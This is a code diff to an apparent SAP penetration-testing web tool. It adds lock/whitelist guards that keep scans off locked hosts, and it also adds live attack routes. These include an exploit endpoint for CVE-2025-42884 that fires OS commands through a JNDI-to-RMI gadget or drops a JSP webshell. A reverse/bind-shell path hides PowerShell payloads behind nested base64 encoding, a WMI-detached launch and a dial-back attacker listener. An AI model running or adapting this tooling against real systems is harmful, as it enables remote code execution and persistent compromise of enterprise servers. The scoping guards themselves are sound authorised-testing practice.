+                if removed_global:
+                    meta = getattr(api.state,
+                                   "global_lock_whitelist_patterns", None)
+                    if isinstance(meta, set):
+                        meta.discard(pl)
+            except Exception as e:
+                try:
+                    logger.warning(
+                        f"Could not update global whitelist: {e}")
+                except Exception:
+                    pass
+        meta = getattr(api.state,
+                       "global_lock_whitelist_patterns", None) or set()
+        glob = [p for p in (api.state.lock_whitelist or [])
+                if str(p).strip().lower() in meta]
+        return {"ok": True,
+                "removed": removed_session,
+                "removed_global": removed_global,
+                "scope": scope,
+                "lock_whitelist": list(api.state.lock_whitelist or []),
+                "global_patterns": glob}
 
     # -- Serve the SPA --
     @app.route("/")
@@ -4386,6 +5093,9 @@ def create_app(api: SAPMAPApi) -> Bottle:
         sn = api.state.scc_nodes.get(host)
         if not sn:
             return json.dumps({"error": f"SCC node {host} not found"})
+        _blk = _scc_locked_response(host, sn, "probe creds")
+        if _blk is not None:
+            return _blk
 
         def _run():
             _task_start(f"scc:{host}:probe_creds", f"SCC {host}: probing default creds")
@@ -4427,6 +5137,9 @@ def create_app(api: SAPMAPApi) -> Bottle:
         sn = api.state.scc_nodes.get(host)
         if not sn:
             return json.dumps({"error": f"SCC node {host} not found"})
+        _blk = _scc_locked_response(host, sn, "pull mappings")
+        if _blk is not None:
+            return _blk
         data = request.json or {}
         user = data.get("username", "")
         pwd = data.get("password", "")
@@ -4842,6 +5555,9 @@ def create_app(api: SAPMAPApi) -> Bottle:
         sn = api.state.scc_nodes.get(host)
         if not sn:
             return json.dumps({"error": f"SCC node {host} not found"})
+        _blk = _scc_locked_response(host, sn, "extract keystore")
+        if _blk is not None:
+            return _blk
         data = request.json or {}
         user = data.get("username", "")
         pwd = data.get("password", "")
@@ -5169,6 +5885,9 @@ def create_app(api: SAPMAPApi) -> Bottle:
         sn = api.state.scc_nodes.get(host)
         if not sn:
             return json.dumps({"error": f"SCC node {host} not found"})
+        _blk = _scc_locked_response(host, sn, "probe mappings")
+        if _blk is not None:
+            return _blk
         if not sn.mappings:
             return json.dumps({"error": "no mappings on this SCC — pull them first"})
 
@@ -5353,6 +6072,9 @@ def create_app(api: SAPMAPApi) -> Bottle:
         sn = api.state.scc_nodes.get(host)
         if not sn:
             return json.dumps({"error": f"SCC node {host} not found"})
+        _blk = _scc_locked_response(host, sn, "download user hashes")
+        if _blk is not None:
+            return _blk
 
         import re as _re
         xml_bytes = None
@@ -6945,6 +7667,17 @@ def create_app(api: SAPMAPApi) -> Bottle:
         host = node.ip or node.hostname
         if not host:
             return False
+        # Issue #85 — the standard-scan chokepoint.  A locked host is excluded
+        # from further automated contact, and this function is the ONE funnel
+        # every auto-scan goes through (manual promote, placeholder promote,
+        # and — the body-keyed bypass this guard closes — the auto-scan of a
+        # fresh on-prem placeholder linked by a BTP destination pull, which
+        # fires IN-PROCESS and never crosses the HTTP lock gate).
+        if _lock.is_locked(api.state, node):
+            _console_lock_blocked(host, f"Standard scan {sid}")
+            print(f"[!] {sid}: host {host} is LOCKED (#85) — standard scan "
+                  f"skipped")
+            return False
         cfg = api.state.scan_config or {}
         inst_from = int(cfg.get("inst_from", 0))
         inst_to = int(cfg.get("inst_to", 99))
@@ -6992,6 +7725,14 @@ def create_app(api: SAPMAPApi) -> Bottle:
                         match.ports.setdefault(p, lbl)
                     if not match.ip and si.ip:
                         match.ip = si.ip
+                    # #248 — adopt a newly-surfaced SAP instance name on a
+                    # rescan.  Previous scan may have missed SAPControl
+                    # (firewall / rate limit) and left instance_name empty;
+                    # a later rescan surfaces it.  Never overwrite a name
+                    # the existing instance already carries (fill-only).
+                    if not getattr(match, "instance_name", "") and getattr(
+                            si, "instance_name", ""):
+                        match.instance_name = si.instance_name
             for attr in ("hostname", "ip", "os_type", "system_type",
                          "sap_release", "kernel", "database"):
                 if not getattr(existing, attr, "") and getattr(
@@ -7048,6 +7789,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
                     node_callback=_cb,
                     scc_callback=lambda s: api.state.scc_nodes.update(
                         {s.host: s}),
+                    hostcontrol_callback=lambda hc: api.state.upsert_host_control_node(hc),
                 )
             except Exception as e:
                 print(f"[-] Standard scan failed on {host}: {e}")
@@ -7084,6 +7826,10 @@ def create_app(api: SAPMAPApi) -> Bottle:
             if promoted.sid == sid:
                 promoted.discovered_via_btp = False
                 api.state.nodes[sid] = promoted
+                # Issue #85 — in-place promote REPLACES the node (bypasses
+                # add_node) and may fill in a newly-resolved hostname; re-check
+                # the whitelist against the promoted identity.
+                api.state._auto_lock(promoted)
                 print(f"[+] Standard scan promoted {sid} in place "
                       f"({promoted.system_type or 'unknown'})")
                 return
@@ -7191,6 +7937,25 @@ def create_app(api: SAPMAPApi) -> Bottle:
             return json.dumps({"error":
                 "No BTP subaccount bound to this SCC — run BTP "
                 "enumerate with a cf token first"})
+
+        # Issue #85 — the PP-impersonation probe CREATES, reads and DELETES a
+        # destination on the subaccount's region API and tunnels through the
+        # SCC.  This is a <sid> route, so the before_request gate only refuses
+        # it when the ON-PREM node is locked; guard here too when the resolved
+        # BTP subaccount OR the Cloud Connector is locked (the cloud/relay
+        # contact the guardrail must exclude).  Refuse BEFORE touching the
+        # token / env / probe thread.
+        if _lock.is_btp_subaccount_locked(api.state, subaccount_uuid):
+            response.status = 423
+            _console_lock_blocked(f"BTP:{(subaccount_uuid or '')[:8]}",
+                                  "verify PP impersonation")
+            return json.dumps({"error": "host_locked",
+                               "message": "BTP subaccount is LOCKED — unlock it "
+                                          "with a recorded reason to re-arm."})
+        _blk = _scc_locked_response(scc_host, scc_node,
+                                    "verify PP impersonation")
+        if _blk is not None:
+            return _blk
 
         # Pick the token: prefer the region attached to the
         # subaccount we just resolved, fall back to any single
@@ -7553,6 +8318,19 @@ def create_app(api: SAPMAPApi) -> Bottle:
                 extract_subdomain_from_token,
             )
             from sapmap_models import BTPSubaccountNode
+            # Issue #85 — this internal auto-sweep bypasses the HTTP layer, so
+            # the lock guard lives here.  The token's bound subaccount UUID is
+            # in its ext_attr.subaccountid claim (already decoded into
+            # ``claims``) — resolve it offline and skip the pull for a locked
+            # subaccount before any region-API contact.
+            _mint_uuid = extract_subaccount_id_from_destination_token(claims)
+            if _mint_uuid and _lock.is_btp_subaccount_locked(
+                    api.state, _mint_uuid):
+                _console_lock_blocked(f"BTP:{_mint_uuid[:8]}",
+                                      "post-mint enumerate")
+                print(f"[!] {sid}: post-mint enumerate skipped — BTP "
+                      f"subaccount {_mint_uuid[:8]} is LOCKED (#85)")
+                return {"error": "host_locked"}
             dests, err, sub_uuid = (
                 pull_destinations_via_destination_token(
                     token, region))
@@ -7958,6 +8736,11 @@ def create_app(api: SAPMAPApi) -> Bottle:
           cert_path:  path to PEM cert on the SAPMAP host
           key_path:   path to PEM private key on the SAPMAP host
           scope:      optional explicit scope request
+          insecure:   default False — TLS is verified (certifi-backed)
+                      and the mint FAILS CLOSED on a cert-verification
+                      error.  Set True only as an explicit engagement
+                      opt-in for a known private-CA / self-signed
+                      sandbox tenant (issue #238 parity).
           auto_enumerate: default True (calls the shared
                       _post_mint_auto_enumerate)
 
@@ -7975,6 +8758,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         cert_path = (data.get("cert_path") or "").strip()
         key_path = (data.get("key_path") or "").strip()
         scope = (data.get("scope") or "").strip()
+        insecure = bool(data.get("insecure"))
 
         missing = [n for n, v in
                     (("uaa_url", uaa_url),
@@ -7986,7 +8770,8 @@ def create_app(api: SAPMAPApi) -> Bottle:
                 f"missing required field(s): {', '.join(missing)}"})
 
         token, err, claims = mint_btp_token_via_local_cert(
-            uaa_url, client_id, cert_path, key_path, scope=scope)
+            uaa_url, client_id, cert_path, key_path, scope=scope,
+            insecure=insecure)
         if err:
             print(f"[-] BTP local-cert mint failed — {err}")
             return json.dumps({"ok": False, "error": err})
@@ -8302,6 +9087,35 @@ def create_app(api: SAPMAPApi) -> Bottle:
             "suppressed": sorted(node.suppressed_instance_nrs),
         })
 
+    @app.route("/api/node/<sid>/forget_suppression", method="POST")
+    def node_forget_suppression(sid):
+        """Issue #92 follow-up — discard the suppression record for an
+        instance nr (ban + cached row), without re-adding anything to
+        node.instances.  The next scan is then free to re-discover this
+        NN from scratch — the escape hatch for mis-attributed instances
+        (the cached row is stale, bringing it back via 'restore' would
+        just reinstate the wrong data).  Same validation + response
+        shape as remove_instance / unsuppress_instance."""
+        response.content_type = "application/json"
+        data = request.json or {}
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        instance_nr = str(data.get("instance_nr") or "").strip()
+        if not instance_nr:
+            return json.dumps({"error": "instance_nr required"})
+        if not (instance_nr.isalnum() and len(instance_nr) <= 4):
+            return json.dumps({"error": "invalid instance_nr"})
+        was = node.forget_suppression(instance_nr)
+        print(f"[*] {sid}: forgot suppression for instance {instance_nr} "
+              f"(was suppressed: {was}; future scans may re-discover it)")
+        return json.dumps({
+            "ok": True,
+            "forgotten": was,
+            "remaining": len(node.instances),
+            "suppressed": sorted(node.suppressed_instance_nrs),
+        })
+
     @app.route("/api/node/<sid>/set_saprouter", method="POST")
     def node_set_saprouter(sid):
         response.content_type = "application/json"
@@ -8400,11 +9214,17 @@ def create_app(api: SAPMAPApi) -> Bottle:
             # This node IS the SAProuter
             saprouter_prefix = f"/H/{router_ip}/S/{router_port}"
 
-        # Collect targets
+        # Collect targets.  Issue #85 — the internal (router-tunnelled) scan is
+        # a first-contact path just like the direct scan, so it MUST apply the
+        # same lock/whitelist pre-scan filter (the HTTP gate only checks the
+        # ROUTER node's own lock state, not the scan TARGETS behind it).
+        _rs_skipped = []
         target_ips = []
         targets_str = (data.get("targets") or "").strip()
         if targets_str:
-            target_ips = sapmap_scanner.parse_targets(targets_str)
+            target_ips, _rs_sk = sapmap_scanner.filter_scan_targets(
+                targets_str, api.state)
+            _rs_skipped.extend(_rs_sk)
 
         auto_targets = data.get("auto_targets", not bool(targets_str))
         if auto_targets and node.saprouter_info:
@@ -8414,12 +9234,31 @@ def create_app(api: SAPMAPApi) -> Bottle:
                 print(f"[*] {sid}: Auto-extracted {len(router_targets)} target(s) "
                       f"from router info: {router_targets[:5]}"
                       f"{'...' if len(router_targets) > 5 else ''}")
-                # Merge, deduplicate, preserve order
+                # Merge, deduplicate, preserve order — but drop any auto target
+                # that is locked or whitelisted (these come straight from the
+                # router's own config and would otherwise be probed unfiltered).
                 existing = set(target_ips)
                 for t in router_targets:
+                    if _lock.is_host_locked(api.state, t):
+                        _rs_skipped.append((t, "locked"))
+                        continue
+                    if _lock.whitelist_match(api.state, t):
+                        _rs_skipped.append((t, "whitelist"))
+                        continue
                     if t not in existing:
                         target_ips.append(t)
                         existing.add(t)
+
+        if _rs_skipped:
+            _rs_hosts = sorted({str(h) for h, _ in _rs_skipped})
+            _rs_prev = ", ".join(_rs_hosts[:8])
+            _rs_more = "" if len(_rs_hosts) <= 8 else f" (+{len(_rs_hosts)-8} more)"
+            print(f"[#] {sid}: Lock/whitelist excluded {len(_rs_skipped)} "
+                  f"router-scan target(s) — {_rs_prev}{_rs_more}")
+            _add_console_line(
+                datetime.now().strftime("%H:%M:%S"),
+                "&#128274; Excluded " + str(len(_rs_skipped)) + " locked / "
+                "whitelisted router-scan target(s) (see log).", "cl-warn")
 
         if not target_ips:
             return json.dumps({"error": "No targets specified and no router info available. "
@@ -8458,6 +9297,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
                     mode=mode,
                     cancel_event=api.cancel_event,
                     node_callback=lambda n: api.state.add_node(n),
+                    hostcontrol_callback=lambda hc: api.state.upsert_host_control_node(hc),
                     verbose=True,
                 )
                 # Add any nodes not yet added via callback
@@ -9680,6 +10520,41 @@ def create_app(api: SAPMAPApi) -> Bottle:
         _bg(f"{sid}:check_cve_31324", "Check CVE-2025-31324", _run)
         return json.dumps({"status": "started"})
 
+    @app.route("/api/node/<sid>/check_cve_2025_42884", method="POST")
+    def node_check_cve_2025_42884(sid):
+        """Non-destructive probe for CVE-2025-42884 (EP PCM admin WS unauth JNDI
+        injection).  Runs the WSDL check + JNDI timing oracle — sends only benign
+        SOAP calls and loopback latency probes, no serialized object.  Java /
+        double-stack only.
+        """
+        response.content_type = "application/json"
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        sys_type = (node.system_type or "").upper()
+        if "JAVA" not in sys_type:
+            return json.dumps({"error": "Not a Java / double-stack system — "
+                                         "CVE-2025-42884 does not apply"})
+
+        def _run():
+            print(f"[*] {sid}: Checking CVE-2025-42884 "
+                  f"(EP PCM admin WS JNDI injection)...")
+            found = sapmap_scanner.check_cve_2025_42884(node)
+            if found:
+                print(f"[!!] {sid}: VULNERABLE — PCM admin WS on port "
+                      f"{node.cve_2025_42884_port} consumes the attacker JNDI env "
+                      f"(unauth, unpatched for Note 3660969). The injection reaches "
+                      f"new InitialContext(env) → RMI deserialization sink. Next: "
+                      f"run the standalone/CLI --rce against an authorised listener.")
+            elif node.cve_2025_42884_verdict:
+                print(f"[*] {sid}: not live ({node.cve_2025_42884_verdict} · "
+                      f"{node.cve_2025_42884_evidence})")
+            else:
+                print(f"[*] {sid}: no AS Java HTTP port exposed the PCM admin WS")
+
+        _bg(f"{sid}:check_cve_42884", "Check CVE-2025-42884", _run)
+        return json.dumps({"status": "started"})
+
     @app.route("/api/node/<sid>/check_cve_2026_58240", method="POST")
     def node_check_cve_2026_58240(sid):
         """Probe MS internal port for the ASCS_GW opcode family
@@ -10438,6 +11313,61 @@ def create_app(api: SAPMAPApi) -> Bottle:
         else:
             wrapped = f"/bin/sh -c {cmd!r}"
         result = sapmap_exploit.execute_cve_2025_31324_via_shell(node, wrapped)
+        return json.dumps(result)
+
+    @app.route("/api/node/<sid>/exploit_cve_2025_42884", method="POST")
+    def node_exploit_cve_2025_42884(sid):
+        """Exploit CVE-2025-42884 (EP PCM JNDI → RMI).
+
+        mode: "command" (default) | "dropshell".
+          "command":   fire one OS command via the blind JNDI→RMI SAPojoChain
+                       gadget (runs as <sid>adm).  No stdout over the channel
+                       UNLESS a JSP webshell is already dropped — then the
+                       command routes through it for captured output.
+          "dropshell": one blind fire writes a tiny JSP webshell into irj/root
+                       and verifies it over HTTP; afterwards the OS Console /
+                       File Browser / Create-User paths get captured output.
+
+        Optional body: command, listener_host, listener_port.  listener_* is
+        the attacker JRMP endpoint the target dials back to (must be reachable
+        FROM the target); defaults to the node's 10KBLAZE attacker-IP override
+        or an auto-detected local source IP, port 1099.  Synchronous.
+        """
+        response.content_type = "application/json"
+        data = request.json or {}
+        node = api.state.get_node(sid)
+        if not node:
+            return json.dumps({"error": f"Node {sid} not found"})
+        if not getattr(node, "cve_2025_42884_vulnerable", False):
+            return json.dumps({"error": "CVE-2025-42884 not confirmed on this "
+                                         "node — run Check first"})
+
+        listener_host = (data.get("listener_host") or "").strip()
+        try:
+            listener_port = int(data.get("listener_port") or 1099)
+        except (TypeError, ValueError):
+            listener_port = 1099
+
+        mode = data.get("mode", "command")
+        if mode == "dropshell":
+            result = sapmap_exploit.drop_cve_2025_42884_shell(
+                node, listener_host=listener_host, listener_port=listener_port)
+            if result.get("success"):
+                print(f"[+] {sid}: CVE-2025-42884 webshell dropped at "
+                      f"{result['shell_url']}")
+            else:
+                print(f"[-] {sid}: 42884 dropshell failed: "
+                      f"{result.get('error', '?')}")
+            return json.dumps(result)
+
+        # mode == "command"
+        cmd = (data.get("command") or "").strip()
+        if not cmd:
+            return json.dumps({"error": "command is required"})
+        # Prefer captured output via a dropped webshell; otherwise this is a
+        # blind Runtime.exec fire (success = gadget delivered, output = []).
+        result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+            node, cmd, listener_host=listener_host, listener_port=listener_port)
         return json.dumps(result)
 
     @app.route("/api/node/<sid>/betrusted_chain", method="POST")
@@ -15266,7 +16196,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         if not node:
             return json.dumps({"error": f"Node {sid} not found"})
 
-        method = data.get("method", "gateway")  # "gateway" | "sxpg" | "cve_31324"
+        method = data.get("method", "gateway")  # gateway|sxpg|cve_31324|cve_42884|…
         cmdline = data.get("cmdline", "").strip()
         command = data.get("command", "").strip()
         params = data.get("params", "").strip()
@@ -15276,7 +16206,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         # Windows vs Linux and wraps in cmd.exe /c or /bin/sh -c internally.
         # Server-side wrapping would double-wrap (e.g. "/bin/sh -c whoami"
         # passed to cmd.exe /c on Windows → path not found).  Skip it.
-        if cmdline and method == "cve_31324":
+        if cmdline and method in ("cve_31324", "cve_42884"):
             command = cmdline
             params = ""
         elif cmdline:
@@ -15375,6 +16305,32 @@ def create_app(api: SAPMAPApi) -> Bottle:
             # otherwise fall back to the blind Runtime.exec gadget.
             full = (command + (" " + params if params else "")).strip()
             result = sapmap_exploit.execute_cve_2025_31324_via_shell(node, full)
+        elif method == "cve_42884":
+            if not getattr(node, "cve_2025_42884_vulnerable", False):
+                return json.dumps({"error": "CVE-2025-42884 not confirmed — "
+                                             "run Check first"})
+            # Route through a JSP webshell dropped via 42884 (captures stdout);
+            # the first command auto-drops one.  Falls back to the blind
+            # JNDI→RMI Runtime.exec gadget (no output) if the drop fails
+            # (e.g. a Linux target).
+            full = cmdline if cmdline else (
+                command + (" " + params if params else "")).strip()
+            listener_host = (data.get("listener_host") or "").strip()
+            try:
+                listener_port = int(data.get("listener_port") or 1099)
+            except (TypeError, ValueError):
+                listener_port = 1099
+            result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+                node, full, listener_host=listener_host,
+                listener_port=listener_port)
+            # Blind fire returns no output — make that legible in the console.
+            if (result.get("success") and not result.get("output")
+                    and result.get("gadget_sent")):
+                result = dict(result)
+                result["output"] = [
+                    "(command fired via CVE-2025-42884 JNDI→RMI gadget as "
+                    "<sid>adm — blind: no stdout over this channel; drop a "
+                    "webshell for captured output)"]
         elif method == "winlpe_system":
             # Elevate to NT AUTHORITY\\SYSTEM via the Windows-LPE picker
             # (EfsPotato preferred, GodPotato fallback, MiniPlasma as a
@@ -15988,6 +16944,60 @@ def create_app(api: SAPMAPApi) -> Bottle:
                     _set_progress("Executing payload (single-shot)...")
                     result = sapmap_exploit.execute_cve_2025_31324_via_shell(
                         node, full_cmd, timeout=45.0)
+            elif method == "cve_42884":
+                # CVE-2025-42884 (EP PCM JNDI → RMI).  A JSP webshell dropped
+                # by one blind fire carries the full PowerShell / shell
+                # payload with no length limit; the blind JNDI→RMI gadget is
+                # the no-webshell / Linux fallback (execute_cve_2025_42884
+                # _via_shell auto-wraps the command Runtime.exec-safe there).
+                # Both the JRMP return listener the target dials back to and
+                # the reverse-shell listener live on local_ip.
+                raw_ps = payload.get("raw_ps_script")
+                if raw_ps:
+                    if shell_mode == "bind":
+                        _set_progress(
+                            "Clearing any old listener on target port...")
+                        kill_cmd = (
+                            f'cmd.exe /C for /f "tokens=5" %P in '
+                            f'(\'netstat -ano ^| findstr :{shell_port} '
+                            f'^| findstr LISTENING\') do '
+                            f'taskkill /F /PID %P >nul 2>&1'
+                        )
+                        try:
+                            sapmap_exploit.execute_cve_2025_42884_via_shell(
+                                node, kill_cmd, listener_host=local_ip,
+                                timeout=30.0)
+                        except Exception:
+                            pass   # best-effort cleanup
+
+                    _set_progress("Executing payload (single-shot)...")
+                    # Same WMI-detached wrapper the cve_31324 path uses: the
+                    # spawned reverse/bind PowerShell inherits no handles from
+                    # the JSP shell's cmd.exe, so no stdio leaks back.
+                    import base64 as _b64
+                    inner_enc = _b64.b64encode(
+                        raw_ps.encode("utf-16-le")).decode("ascii")
+                    wrapper_ps = (
+                        f'[void]([wmiclass]"Win32_Process").Create('
+                        f'"powershell.exe -NoProfile '
+                        f'-EncodedCommand {inner_enc}")'
+                    )
+                    outer_enc = _b64.b64encode(
+                        wrapper_ps.encode("utf-16-le")).decode("ascii")
+                    full_cmd = (f"powershell.exe -NoProfile "
+                                f"-EncodedCommand {outer_enc}")
+                    result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+                        node, full_cmd, listener_host=local_ip, timeout=45.0)
+                else:
+                    # Non-Windows payload (Linux python3 one-liner) — the blind
+                    # gadget wraps it as `bash -c {echo,<b64>}|{base64,-d}|bash`.
+                    full_cmd = (payload["command"] + " " +
+                                payload["params"]).strip()
+                    if shell_mode == "bind":
+                        full_cmd = f"nohup {full_cmd} >/dev/null 2>&1 &"
+                    _set_progress("Executing payload (single-shot)...")
+                    result = sapmap_exploit.execute_cve_2025_42884_via_shell(
+                        node, full_cmd, listener_host=local_ip, timeout=45.0)
             elif method == "winlpe_system":
                 # Spawn the shell payload as NT AUTHORITY\\SYSTEM via the
                 # Windows-LPE picker.  Reuses the same WMI-detached
@@ -18111,11 +19121,16 @@ def create_app(api: SAPMAPApi) -> Bottle:
             if not creds:
                 print(f"[-] No credentials available for {sid}")
                 return
-            tgt_host = tgt_node.ip or tgt_node.hostname
             # Pick the target's gateway port SNC-aware (#172): an SNC
             # system's registered-program gateway is gw/snc_port (4800+NN),
             # not the plain 33NN which is typically firewalled.
             gw_port = sapmap_rfc._resolve_gateway_service(tgt_node)
+            # Issue #255 — SERVER_NAME + GATEWAY_HOST must be the host
+            # of the INSTANCE that owns gw_port on tgt_node (previously
+            # pinned to tgt_node.ip — wrong box when the target node's
+            # gateway lives off its MS host on a multi-host target).
+            tgt_host = (sapmap_rfc._sapxpg_dest_host(tgt_node, gw_port)
+                        or tgt_node.ip or tgt_node.hostname)
             print(f"[*] Creating TCP/IP dest from {sid} → "
                   f"{target_sid} ({tgt_host}, gw={gw_port})...")
             # Phase 3b: when the SOURCE node's gateway is firewalled,
@@ -19630,6 +20645,18 @@ def create_app(api: SAPMAPApi) -> Bottle:
 
         # Auto-enrich via RFC_SYSTEM_INFO in background
         def _enrich():
+            # Issue #85 — create-then-probe guard.  /api/node/add always ADDS
+            # the node (inventory stays visible), but if its host is already
+            # locked — host-scoped, e.g. another SID on the same host was
+            # locked earlier — the RFC_SYSTEM_INFO probe below is live contact
+            # and must be skipped.  add_node + this probe run inside the one
+            # admitted request, so the path-keyed HTTP gate never sees it.
+            if _lock.is_locked(api.state, node):
+                _console_lock_blocked(node.ip or node.hostname,
+                                      f"Auto-enrich {sid}")
+                print(f"[!] {sid}: host is LOCKED (#85) — added to map but "
+                      f"auto-enrich (RFC_SYSTEM_INFO) skipped")
+                return
             host = node.ip or node.hostname
             gw_port = int(f"33{nr}")
             inst_nrs = [nr]
@@ -19928,6 +20955,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
           scan_gw:          bool  (default true)
           scan_10kblaze:    bool  (default false — slow MS-betrusted chain)
           scan_cve_31324:   bool  (default true)
+          scan_cve_42884:   bool  (default true — Java EP PCM JNDI inj.)
           scan_recon:       bool  (default true)
           include_icmad_detection:       bool (default true)
           include_router_info_detection: bool (default true)
@@ -19946,6 +20974,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
             scan_gw=bool(data.get("scan_gw", True)),
             scan_10kblaze=bool(data.get("scan_10kblaze", False)),
             scan_cve_31324=bool(data.get("scan_cve_31324", True)),
+            scan_cve_42884=bool(data.get("scan_cve_42884", True)),
             scan_recon=bool(data.get("scan_recon", True)),
             include_icmad_detection=bool(
                 data.get("include_icmad_detection", True)),
@@ -20462,7 +21491,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
     @app.route("/api/actions/check_all_gw", method="POST")
     def actions_check_all_gw():
         response.content_type = "application/json"
-        nodes = list(api.state.nodes.values())
+        nodes = _lock.actionable_nodes(api.state)   # #85: skip locked hosts
         if len(nodes) < 2:
             return json.dumps({"error": "Need at least 2 systems on the map"})
 
@@ -20478,7 +21507,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
     def actions_check_all_ms():
         """Check MS internal port (CVE-2020-6207) on all nodes."""
         response.content_type = "application/json"
-        nodes = list(api.state.nodes.values())
+        nodes = _lock.actionable_nodes(api.state)   # #85: skip locked hosts
 
         def _run():
             for node in nodes:
@@ -20493,7 +21522,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         """Probe every ABAP / double-stack node for CVE-2026-58240
         (MS ASCS_GW rogue registration).  Read-only."""
         response.content_type = "application/json"
-        nodes = [n for n in api.state.nodes.values()
+        nodes = [n for n in _lock.actionable_nodes(api.state)   # #85 skip locked
                  if "ABAP" in (n.system_type or "").upper()
                  or "DUAL" in (n.system_type or "").upper()]
         if not nodes:
@@ -20521,7 +21550,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         check is meaningful.
         """
         response.content_type = "application/json"
-        nodes = [n for n in api.state.nodes.values()
+        nodes = [n for n in _lock.actionable_nodes(api.state)   # #85 skip locked
                  if "JAVA" in (n.system_type or "").upper()]
         if not nodes:
             return json.dumps({"error": "No Java / double-stack systems on "
@@ -20539,6 +21568,33 @@ def create_app(api: SAPMAPApi) -> Bottle:
         _bg("_check_all_cve_31324", "Check All CVE-2025-31324", _run)
         return json.dumps({"status": "started", "systems": len(nodes)})
 
+    @app.route("/api/actions/check_all_cve_42884", method="POST")
+    def actions_check_all_cve_42884():
+        """Probe every Java / double-stack node for CVE-2025-42884.
+
+        Pure-ABAP nodes are skipped (the PCM admin WS lives on the Java
+        stack / Enterprise Portal), so the loop only hits candidates where
+        the check is meaningful.  Non-destructive (WSDL + timing oracle).
+        """
+        response.content_type = "application/json"
+        nodes = [n for n in api.state.nodes.values()
+                 if "JAVA" in (n.system_type or "").upper()]
+        if not nodes:
+            return json.dumps({"error": "No Java / double-stack systems on "
+                                         "the map"})
+
+        def _run():
+            for node in nodes:
+                print(f"[*] {node.sid}: check_cve_2025_42884 "
+                      f"({node.ip})")
+                try:
+                    sapmap_scanner.check_cve_2025_42884(node)
+                except Exception as e:
+                    print(f"[-] {node.sid}: check_cve_42884 failed: {e}")
+
+        _bg("_check_all_cve_42884", "Check All CVE-2025-42884", _run)
+        return json.dumps({"status": "started", "systems": len(nodes)})
+
     @app.route("/api/actions/check_all_cve_6287", method="POST")
     def actions_check_all_cve_6287():
         """Probe every Java / double-stack node for CVE-2020-6287 (RECON).
@@ -20549,7 +21605,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         `create_user_java` action).
         """
         response.content_type = "application/json"
-        nodes = [n for n in api.state.nodes.values()
+        nodes = [n for n in _lock.actionable_nodes(api.state)   # #85 skip locked
                  if "JAVA" in (n.system_type or "").upper()]
         if not nodes:
             return json.dumps({"error": "No Java / double-stack systems on "
@@ -20579,7 +21635,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         """
         response.content_type = "application/json"
         nodes = []
-        for n in api.state.nodes.values():
+        for n in _lock.actionable_nodes(api.state):   # #85: skip locked hosts
             st = (n.system_type or "").upper()
             if ("ABAP" in st or "JAVA" in st
                     or "WEB_DISPATCHER" in st
@@ -20617,7 +21673,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         """
         response.content_type = "application/json"
         nodes = []
-        for n in api.state.nodes.values():
+        for n in _lock.actionable_nodes(api.state):   # #85: skip locked hosts
             if "SAPROUTER" in (n.system_type or "").upper():
                 nodes.append(n)
                 continue
@@ -20688,7 +21744,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         yet fingerprint the MS HTTP port on."""
         response.content_type = "application/json"
         eligible = []
-        for n in api.state.nodes.values():
+        for n in _lock.actionable_nodes(api.state):   # #85: skip locked hosts
             st = (n.system_type or "").upper()
             if "SAPROUTER" in st:
                 continue
@@ -20732,7 +21788,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         """
         response.content_type = "application/json"
         targets = []
-        for n in api.state.nodes.values():
+        for n in _lock.actionable_nodes(api.state):   # #85: skip locked hosts
             is_router = "SAPROUTER" in (n.system_type or "").upper()
             if is_router:
                 targets.append((n, "router"))
@@ -20861,7 +21917,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
         response.content_type = "application/json"
         data = request.json or {}
         attacker_ip = data.get("attacker_ip", "").strip()
-        nodes = list(api.state.nodes.values())
+        nodes = _lock.actionable_nodes(api.state)   # #85: skip locked hosts
 
         stop_event = threading.Event()
         key = "_check_all_betrusted"
@@ -20931,6 +21987,7 @@ def create_app(api: SAPMAPApi) -> Bottle:
           - gw            — every node
           - ms            — every node (39NN probe)
           - cve_31324     — Java / double-stack only
+          - cve_42884     — Java / double-stack only (EP PCM JNDI inj.)
           - cve_6287      — Java / double-stack only
           - cve_22536     — every HTTP-serving stack (ABAP/Java/WD)
           - router_info   — SAProuter nodes only
@@ -20942,12 +21999,18 @@ def create_app(api: SAPMAPApi) -> Bottle:
         response.content_type = "application/json"
         data = request.json or {}
         selected = data.get("checks") or {
-            "gw": True, "ms": True, "cve_31324": True,
-            "cve_6287": True, "cve_22536": True, "router_info": True,
+            "gw": True, "ms": True, "cve_31324": True, "cve_42884": True,
+            "cve_6287": True, "cve_22536": True,
+            # CVE-2026-58240 (MS ASCS_GW rogue registration) is a passive
+            # pre-auth check like the other CVEs — include it in the no-body
+            # default so MCP (all_vulns) and scripted (check_all_vulns)
+            # sweeps don't silently skip the newest ABAP MS CVE.
+            "cve_58240": True,
+            "router_info": True,
             "ms_info": True,
             "default_creds": False,
         }
-        nodes = list(api.state.nodes.values())
+        nodes = _lock.actionable_nodes(api.state)   # #85: skip locked hosts
         if not nodes:
             return json.dumps({"error": "No systems on the map"})
 
@@ -21007,6 +22070,17 @@ def create_app(api: SAPMAPApi) -> Bottle:
                         sapmap_scanner.check_cve_2025_31324(node)
                     except Exception as e:
                         print(f"[-] {node.sid}: check_cve_31324 failed: {e}")
+                    if sapmap_stop.is_stop_requested():
+                        print(f"[!] STOP — vuln sweep aborted")
+                        return
+
+                # 3b. CVE-2025-42884 — Java / double-stack only (EP PCM JNDI)
+                if selected.get("cve_42884") and is_java:
+                    try:
